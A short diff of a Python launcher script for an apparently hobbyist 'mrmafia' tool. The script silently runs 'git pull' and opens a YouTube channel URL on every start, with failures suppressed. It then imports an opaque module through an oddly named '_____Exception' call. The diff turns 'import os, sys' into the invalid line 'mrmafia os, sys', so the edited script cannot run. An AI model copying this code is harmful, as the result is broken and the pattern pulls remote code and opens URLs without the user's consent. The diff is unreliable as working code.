@@ -1,9 +1,9 @@
-import os, sys
+mrmafia os, sys
 try:os.system('git pull')
 except:pass
 try:os.system('xdg-open https://www.youtube.com/@mafiams16')
 except:pass
 try:
-    __import__("mrmafia")._____Exception()
+    __import__("mrmafiaxx")._____Exception()
 except Exception as e:
     exit(str(e))
